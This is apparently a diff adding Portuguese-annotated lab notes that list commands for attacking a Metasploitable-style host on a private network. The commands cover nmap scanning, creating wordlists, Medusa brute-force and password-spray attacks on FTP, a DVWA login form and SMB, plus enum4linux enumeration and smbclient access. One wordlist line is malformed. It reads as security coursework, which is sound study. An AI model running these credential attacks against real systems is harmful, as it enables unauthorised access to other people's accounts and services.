@@ -1,0 +1,24 @@
+ping -c 3 192.168.56.102  (PINGAR ENDEREÇO)
+
+nmap -sV -p 21,22,80,445,139 192.168.56.102 (TESTAR PORTAS E BUSCAR VULNERABILIDADES)
+  
+ftp 192.168.56.102 (TENTAR ACESSAR SERVIÇO FTP)
+   
+echo -e 'user\nmsfadmin\nadmin\nroot' > users.txt (CRIAR WORDLIST DE USUARIOS)
+  
+echo -e '123456\npassword\nqwerty\nmsfadmin' > pass.txt (CRIAR WORDLIST DE SENHAS)
+ 
+medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6 (UTILIZAR MEDUSA PARA UM ATAQUE DE FORÇA BRUTA AO SERVIÇO FTP USANDO AS WORDLISTS JA CRIADAS)
+      
+medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \      -m PAGE:'/dvwa/login.php' \  -m FORM: 'username=^USER^&password=^PASS^&Login=Login' \  -m 'FAIL=Login failed' -t 6 (UTILIZAR MEDUSA PARA UM ATAQUE DE FORÇA BRUTA A UM FORMULARIO HTTP, USANDO AS WORDLISTS JA CRIADAS)
+
+enum4linux -a 192.168.56.102 | tee enum4_output.txt (UTILIZAR A FERRAMENTA DE ENUMERAÇÃO E CRIAR UM ARQUIVO TXT COM A SAIDA DO COMANDO) 
+
+less enum4_output.txt  (ABRIR O AQUIVO GERADO COM O COMANDO ANTERIOR)
+
+echo -e 'user\nmsfadmin\nservice' > smb_users.txt  (CRIAR WORDLIST DE USUARIOS)
+-e 'password\n123456\nWelcome123\nmsfadmin\' > senhas_spray.txt (CRIAR WORDLIST DE SENHAS)
+   
+medusa -h 192.168.56.102 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50 (UTILIZAR MEDUSA PARA UM ATAQUE DE FORÇA BRUTA A SERVIÇO SMB, USANDO AS WORDLISTS JA CRIADAS, POREM AGORA UTILIZANDO A TECNICA DE SPRAY ONDE UMA SENHA É TESTADA PARA USUARIOS DIFERENTES)
+
+smbclient -L //192.168.56.102 -U msfadmin (COMANDO PARA ACESSAR O SERVIÇO SMB)
